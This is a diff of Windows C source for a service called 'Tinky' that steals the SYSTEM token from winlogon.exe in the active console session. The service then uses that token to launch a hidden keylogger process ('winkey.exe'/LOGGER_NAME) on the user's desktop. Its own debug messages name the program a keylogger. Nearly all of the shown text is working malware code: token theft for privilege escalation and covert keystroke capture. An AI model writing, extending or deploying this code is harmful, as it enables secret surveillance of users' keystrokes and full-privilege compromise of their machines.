@@ -1,71 +1,69 @@
 #include "tinky.h"
 #include <tchar.h>
+#include <tlhelp32.h>
 
-DWORD WINAPI ServiceWorkerThread(LPVOID lpParam) {
-    (void)lpParam;
+HANDLE impersonate_system_token() {
+    PROCESSENTRY32 pe32;
+    HANDLE hProcessSnap = NULL;
+    HANDLE hProcess = NULL;
     HANDLE hToken = NULL;
-    HANDLE hSystemToken = NULL;
-    HANDLE hKeyloggerProcess = NULL;
-    STARTUPINFO startup_info;
-    PROCESS_INFORMATION process_info;
-    TCHAR keyloggerPath[MAX_PATH];
+    HANDLE hNewToken = NULL;
+    DWORD sessionID = 0;
+    DWORD processSessionId = 0;
 
-    if (!OpenProcessToken(GetCurrentProcess(), TOKEN_DUPLICATE | TOKEN_QUERY,
-                          &hToken)) {
-        OutputDebugString("Tinky: Failed to open process token");
-        return GetLastError();
+    pe32.dwSize = sizeof(PROCESSENTRY32);
+    hProcessSnap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (hProcessSnap == INVALID_HANDLE_VALUE) {
+        return NULL;
     }
 
-    if (!DuplicateTokenEx(hToken, TOKEN_ALL_ACCESS, NULL, SecurityImpersonation,
-                          TokenPrimary, &hSystemToken)) {
-        OutputDebugString("Tinky: Failed to duplicate token");
-        CloseHandle(hToken);
-        return GetLastError();
+    sessionID = WTSGetActiveConsoleSessionId();
+
+    if (!Process32First(hProcessSnap, &pe32)) {
+        CloseHandle(hProcessSnap);
+        return NULL;
     }
 
-    if (GetModuleFileName(NULL, keyloggerPath, MAX_PATH) == 0) {
-        OutputDebugString("Tinky: Failed to get module filename");
-        CloseHandle(hSystemToken);
-        CloseHandle(hToken);
-        return GetLastError();
-    }
+    do {
+        if (lstrcmpi(pe32.szExeFile, TEXT("winlogon.exe")) == 0) {
+            processSessionId = 0;
+            if (!ProcessIdToSessionId(pe32.th32ProcessID, &processSessionId)) {
+                continue;
+            }
 
-    TCHAR *lastBackslash = _tcsrchr(keyloggerPath, '\\');
-    if (lastBackslash != NULL) {
-        _tcscpy_s(lastBackslash + 1,
-                  MAX_PATH - (lastBackslash - keyloggerPath + 1),
-                  TEXT("winkey.exe"));
-    }
+            if (processSessionId == sessionID) {
+                hProcess =
+                    OpenProcess(PROCESS_ALL_ACCESS, FALSE, pe32.th32ProcessID);
+                if (hProcess == NULL) {
+                    continue;
+                }
 
-    ZeroMemory(&startup_info, sizeof(startup_info));
-    startup_info.cb = sizeof(startup_info);
-    ZeroMemory(&process_info, sizeof(process_info));
+                if (!OpenProcessToken(hProcess,
+                                      TOKEN_DUPLICATE | TOKEN_ASSIGN_PRIMARY |
+                                          TOKEN_QUERY,
+                                      &hToken)) {
+                    CloseHandle(hProcess);
+                    continue;
+                }
 
-    if (!CreateProcessAsUser(hSystemToken, keyloggerPath, NULL, NULL, NULL,
-                             FALSE, CREATE_NO_WINDOW, NULL, NULL, &startup_info,
-                             &process_info)) {
-        OutputDebugString("Tinky: Failed to create process as user");
-        CloseHandle(hSystemToken);
-        CloseHandle(hToken);
-        return GetLastError();
-    }
+                if (!DuplicateTokenEx(hToken, TOKEN_ALL_ACCESS, NULL,
+                                      SecurityImpersonation, TokenPrimary,
+                                      &hNewToken)) {
+                    CloseHandle(hToken);
+                    CloseHandle(hProcess);
+                    continue;
+                }
 
-    OutputDebugString("Tinky: Keylogger launched successfully");
-    hKeyloggerProcess = process_info.hProcess;
-    CloseHandle(process_info.hThread);
-    CloseHandle(hSystemToken);
-    CloseHandle(hToken);
+                CloseHandle(hToken);
+                CloseHandle(hProcess);
+                CloseHandle(hProcessSnap);
+                return hNewToken;
+            }
+        }
+    } while (Process32Next(hProcessSnap, &pe32));
 
-    while (WaitForSingleObject(service_stop_event, 0) != WAIT_OBJECT_0) {
-        Sleep(1000);
-    }
-
-    if (hKeyloggerProcess != NULL) {
-        TerminateProcess(hKeyloggerProcess, 0);
-        CloseHandle(hKeyloggerProcess);
-    }
-
-    return ERROR_SUCCESS;
+    CloseHandle(hProcessSnap);
+    return NULL;
 }
 
 VOID WINAPI ServiceMain(DWORD argc, LPTSTR *argv) {
@@ -115,10 +113,60 @@ VOID WINAPI ServiceMain(DWORD argc, LPTSTR *argv) {
             "Tinky: ServiceMain: SetServiceStatus returned error");
     }
 
-    HANDLE hThread = CreateThread(NULL, 0, ServiceWorkerThread, NULL, 0, NULL);
+    HANDLE hToken = NULL;
+    HANDLE hSystemToken = NULL;
+    HANDLE hKeyloggerProcess = NULL;
+    STARTUPINFO startup_info;
+    PROCESS_INFORMATION process_info;
+    TCHAR keyloggerPath[MAX_PATH];
 
-    WaitForSingleObject(hThread, INFINITE);
+    if (GetModuleFileName(NULL, keyloggerPath, MAX_PATH) == 0) {
+        OutputDebugString("Tinky: Failed to get module filename");
+        goto CLEANUP;
+    }
 
+    TCHAR *lastBackslash = _tcsrchr(keyloggerPath, '\\');
+    if (lastBackslash != NULL) {
+        _tcscpy_s(lastBackslash + 1,
+                  MAX_PATH - (lastBackslash - keyloggerPath + 1), LOGGER_NAME);
+    }
+
+    ZeroMemory(&startup_info, sizeof(startup_info));
+    startup_info.cb = sizeof(startup_info);
+    startup_info.lpDesktop = TEXT("winsta0\\default");
+    ZeroMemory(&process_info, sizeof(process_info));
+
+    hSystemToken = impersonate_system_token();
+    if (hSystemToken == NULL) {
+        OutputDebugString("Tinky: Failed to impersonate system token");
+        goto CLEANUP;
+    }
+
+    if (!CreateProcessAsUser(hSystemToken, keyloggerPath, NULL, NULL, NULL,
+                             FALSE, CREATE_NO_WINDOW, NULL, NULL, &startup_info,
+                             &process_info)) {
+        OutputDebugString("Tinky: Failed to create process as user");
+        CloseHandle(hSystemToken);
+        CloseHandle(hToken);
+        goto CLEANUP;
+    }
+
+    OutputDebugString("Tinky: Keylogger launched successfully");
+    hKeyloggerProcess = process_info.hProcess;
+    CloseHandle(process_info.hThread);
+    CloseHandle(hSystemToken);
+    CloseHandle(hToken);
+
+    while (WaitForSingleObject(service_stop_event, 0) != WAIT_OBJECT_0) {
+        Sleep(1000);
+    }
+
+    if (hKeyloggerProcess != NULL) {
+        TerminateProcess(hKeyloggerProcess, 0);
+        CloseHandle(hKeyloggerProcess);
+    }
+
+CLEANUP:
     CloseHandle(service_stop_event);
     service_status.dwControlsAccepted = 0;
     service_status.dwCurrentState = SERVICE_STOPPED;
